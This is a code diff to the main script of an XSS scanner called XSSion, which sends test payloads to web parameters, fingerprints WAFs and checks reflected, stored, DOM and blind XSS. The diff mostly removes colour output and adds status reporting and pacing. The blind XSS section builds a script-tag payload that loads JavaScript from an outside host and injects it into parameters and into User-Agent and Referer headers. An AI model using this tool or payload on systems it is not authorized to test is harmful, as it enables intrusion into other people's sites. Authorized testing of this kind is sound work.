@@ -7,8 +7,6 @@ import sys
 import urllib.parse
 from concurrent.futures import ThreadPoolExecutor, as_completed
 
-from termcolor import colored
-
 from utils import http, waf as wafmod, context as ctxmod, payloads as plmod
 from utils import detectors, browser, crawler, scope
 from utils.printer import Reporter
@@ -17,7 +15,7 @@ VERSION = "4.1.0"
 
 
 def banner():
-    print(colored(r"""
+    print(r"""
       __            ___           ___                        ___           ___
      |  |\         /  /\         /  /\           ___        /  /\         /  /\
      |  |:|       /  /::\       /  /::\         /__/\      /  /::\       /  /:|:|
@@ -32,19 +30,19 @@ def banner():
 
         XSSion v4.1 - Authorized XSS Scanner
         Made by: @alhamrizvii
-""", "red"))
+""")
 
 
 def show_features():
     banner()
-    print(colored("\n[ XSSion v4.1 - Features ]\n", "green"))
+    print("\n[ XSSion v4.1 - Features ]\n")
     feats = [
         "Concurrent scanning with pooled HTTP connections",
         "Global request pacing and a hard request budget",
         "Same-origin crawling, exact-host allowlists, and GET form discovery",
         "Reflection context detection and escaped-echo filtering",
         "Context-aware test payload generation and configurable caps",
-        "Optional WAF identification with conservative auto-throttling",
+        "Passive WAF/edge fingerprinting with confidence and conservative pacing",
         "Stored XSS checks and DOM source-to-sink heuristics",
         "Optional headless execution confirmation with Playwright",
         "TLS certificate verification by default; --insecure is opt-in",
@@ -52,8 +50,8 @@ def show_features():
         "Verbose output, custom headers, and GET/POST requests",
     ]
     for feature in feats:
-        print(colored("  ✔ " + feature, "cyan"))
-    print(colored(f"\nVersion: {VERSION}", "yellow"))
+        print("  * " + feature)
+    print(f"\nVersion: {VERSION}")
     sys.exit(0)
 
 
@@ -110,6 +108,16 @@ def build_parser():
     p.add_argument("--no-banner", action="store_true", help="Hide banner")
     p.add_argument("--version", action="version", version=f"XSSion {VERSION}")
     return p
+
+
+def _report_http_statuses(rep, controller):
+    counts = controller.status_counts
+    if counts:
+        details = ", ".join(f"{code}={counts[code]}" for code in sorted(counts))
+        rep.info("HTTP response status counts: " + details)
+    if controller.stop_status is not None:
+        rep.warn("Scan paused after HTTP status %d; remaining requests were skipped."
+                 % controller.stop_status)
 
 
 def _validate_args(args, parser):
@@ -202,44 +210,54 @@ def main():
 
     if not targets:
         rep.bad("No parameters found (URL has none and --crawl found none).")
+        _report_http_statuses(rep, controller)
+        if controller.exhausted:
+            rep.warn("Request budget exhausted before a parameterized target was found.")
         sys.exit(1)
 
     # ---- WAF identification and conservative tuning ----
     threads, delay = args.threads, args.delay
     waf = None
-    if not args.no_waf and not controller.exhausted:
+    if not args.no_waf and not controller.halted:
         rep.info("Identifying WAF signals...")
         waf = wafmod.fingerprint(session, targets[0][0], targets[0][1],
                                  args.timeout, controller=controller,
                                  verify_tls=verify_tls)
         if waf["detected"]:
-            rep.warn("WAF signal detected: %s%s" %
-                     (waf["name"], " (blocking)" if waf["blocked"] else ""))
+            rep.warn("WAF/edge signal: %s (%s, %s confidence)%s" %
+                     (waf["name"], waf["kind"], waf["confidence"],
+                      "; blocking response" if waf["blocked"] else ""))
+            if waf.get("evidence"):
+                rep.info("Fingerprint evidence: " + ", ".join(waf["evidence"]))
+        elif waf["blocked"]:
+            rep.warn("Unidentified filtering signal in benign probe (HTTP %s)."
+                     % (waf.get("status_code") or "unknown"))
+        else:
+            rep.good("No WAF/edge signature detected")
+        if waf["detected"] or waf["blocked"]:
             threads, delay = wafmod.throttle_profile(waf, threads, delay)
             controller.set_delay(delay)
             rep.info("Auto-tuned pacing: threads=%d delay=%.1fs" % (threads, delay))
-        else:
-            rep.good("No WAF signal detected")
 
-    print(colored("[+] Targets       :", "green"), len(targets))
-    print(colored("[+] Base payloads :", "green"), len(base_payloads))
-    print(colored("[+] Method        :", "green"), args.method)
-    print(colored("[+] Threads       :", "green"), threads)
-    print(colored("[+] Request budget:", "green"),
+    print("[+] Targets       :", len(targets))
+    print("[+] Base payloads :", len(base_payloads))
+    print("[+] Method        :", args.method)
+    print("[+] Threads       :", threads)
+    print("[+] Request budget:",
           "unlimited" if args.max_requests == 0 else args.max_requests)
-    print(colored("[+] TLS verify    :", "green"), "off" if args.insecure else "on")
-    print(colored("[+] Mutations     :", "green"), "off" if args.no_mutate else "on")
-    print(colored("[+] Confirm       :", "green"),
+    print("[+] TLS verify    :", "off" if args.insecure else "on")
+    print("[+] Mutations     :", "off" if args.no_mutate else "on")
+    print("[+] Confirm       :",
           ("on" if browser.available() else "unavailable") if args.confirm else "off")
-    print(colored("-" * 64, "red"))
+    print("-" * 64)
 
     # ---- per-target scan ----
     for url, params in targets:
-        if controller.exhausted:
+        if controller.halted:
             break
         rep.info("Scanning %s" % url)
         for param in params:
-            if controller.exhausted:
+            if controller.halted:
                 break
             # charset probe
             charset_info = None
@@ -250,11 +268,11 @@ def main():
                 )
                 viable = [name for name, ok in charset_info.items() if ok]
                 if viable:
-                    rep.v(1, "    [charset] viable encodings: %s" % ", ".join(viable), "cyan")
+                    rep.v(1, "    [charset] viable encodings: %s" % ", ".join(viable))
 
             # reflection probe -> context
             contexts = []
-            if not args.no_probe and not controller.exhausted:
+            if not args.no_probe and not controller.halted:
                 marker = ctxmod.rand_marker()
                 response = http.send(
                     session, url, params, param, marker,
@@ -266,10 +284,10 @@ def main():
                     rep.good("Param '%s' reflects (context=%s)" %
                              (param, ",".join(contexts) or "?"))
                 else:
-                    rep.v(1, "    [no-reflect] %s" % param, "cyan")
+                    rep.v(1, "    [no-reflect] %s" % param)
                     if args.no_smart:
                         continue
-            if controller.exhausted:
+            if controller.halted:
                 break
 
             # build payload set (file + context-specific checks + configured mutations)
@@ -278,8 +296,9 @@ def main():
                 base_payloads, smart_contexts, waf=waf,
                 charset_info=charset_info, mutate_on=not args.no_mutate,
                 max_variants=args.max_variants, max_total=args.max_payloads,
+                smart_on=not args.no_smart,
             )
-            rep.v(1, "    [payloads] %d for param '%s'" % (len(payload_set), param), "cyan")
+            rep.v(1, "    [payloads] %d for param '%s'" % (len(payload_set), param))
             if dropped:
                 rep.warn("capped payloads for '%s': %d dropped (--max-payloads=%d)"
                          % (param, dropped, args.max_payloads))
@@ -292,7 +311,8 @@ def main():
                 )
                 if response is None:
                     return None
-                if getattr(response, "status_code", 200) in (403, 429, 406):
+                status_code = getattr(response, "status_code", 200)
+                if status_code < 200 or status_code >= 300:
                     return None
                 hit, contexts_found = detectors.reflected(
                     payload, getattr(response, "text", "") or "")
@@ -311,11 +331,11 @@ def main():
                                 result["url"], detail="context=" + result["context"])
 
     # ---- stored XSS ----
-    if args.stored_url and not controller.exhausted:
+    if args.stored_url and not controller.halted:
         rep.info("Checking for stored XSS across %d URL(s)..." % len(args.stored_url))
         for url, params in targets:
             for param in params:
-                if controller.exhausted:
+                if controller.halted:
                     break
                 hits = detectors.stored(
                     session, url, params, param, args.stored_url,
@@ -327,10 +347,10 @@ def main():
                             detail="marker=%s injected via %s" % (hit["marker"], url))
 
     # ---- DOM static analysis ----
-    if args.dom and not controller.exhausted:
+    if args.dom and not controller.halted:
         rep.info("Running DOM XSS static analysis...")
         for url, params in targets:
-            if controller.exhausted:
+            if controller.halted:
                 break
             response = http.fetch(session, url, timeout=args.timeout,
                                   controller=controller, verify_tls=verify_tls)
@@ -342,7 +362,7 @@ def main():
                         detail="sources=%s sinks=%s" % (dom["sources"], dom["sinks"]))
             elif dom["sinks"]:
                 rep.v(1, "    [dom] sinks but no source @ %s: %s"
-                      % (url, dom["sinks"]), "cyan")
+                      % (url, dom["sinks"]))
 
     # ---- headless execution confirmation ----
     if args.confirm:
@@ -353,7 +373,7 @@ def main():
             candidates = [finding for finding in list(rep.findings)
                           if finding["type"] in ("REFLECTED", "DOM")]
             for finding in candidates:
-                if controller.exhausted:
+                if controller.halted:
                     break
                 result = browser.confirm(
                     finding["url"], timeout_ms=args.headless_timeout,
@@ -366,10 +386,10 @@ def main():
                             finding["url"], detail="signals=%s" % result["signals"])
                 elif result.get("error"):
                     rep.v(1, "    [confirm] %s -> %s"
-                          % (finding["url"], result["error"]), "cyan")
+                          % (finding["url"], result["error"]))
 
     # ---- blind XSS ----
-    if args.blind and not controller.exhausted:
+    if args.blind and not controller.halted:
         rep.info("Sending blind XSS test markers...")
         blind_payload = f'"><script src={args.blind}></script>'
         header_payloads = {"User-Agent": blind_payload, "Referer": blind_payload} \
@@ -377,7 +397,7 @@ def main():
         sent = 0
         for url, params in targets:
             for param in params:
-                if controller.exhausted:
+                if controller.halted:
                     break
                 response = http.send(
                     session, url, params, param, blind_payload, method=args.method,
@@ -407,20 +427,26 @@ def main():
 
     # ---- summary ----
     counts = rep.counts()
-    print(colored("-" * 64, "red"))
-    print(colored("[✓] Scan completed", "green"))
-    print(colored("[✓] Requests    :", "green"), controller.count)
+    print("-" * 64)
+    if controller.stop_status is not None:
+        print("[!] Scan stopped early")
+    else:
+        print("[✓] Scan completed")
+    print("[✓] Requests    :", controller.count)
+    _report_http_statuses(rep, controller)
     if controller.exhausted:
         rep.warn("Request budget exhausted; remaining checks were skipped.")
     if waf and waf.get("detected"):
-        print(colored("[✓] WAF signal  :", "green"), waf["name"])
+        print("[✓] WAF/edge    :", waf["name"], "(" + waf["confidence"] + ")")
+    elif waf and waf.get("blocked"):
+        print("[!] Filter signal:", waf.get("status_code") or "response text")
     for kind in ("CONFIRMED", "STORED", "REFLECTED", "DOM", "BLIND"):
         if counts.get(kind):
-            print(colored("[✓] %-11s:" % kind, "green"), counts[kind])
+            print("[✓] %-11s:" % kind, counts[kind])
     if report_paths:
-        print(colored("[✓] Reports     :", "green"), ", ".join(report_paths))
+        print("[✓] Reports     :", ", ".join(report_paths))
     if not rep.findings:
-        print(colored("[i] No findings.", "yellow"))
+        print("[i] No findings.")
 
 
 if __name__ == "__main__":
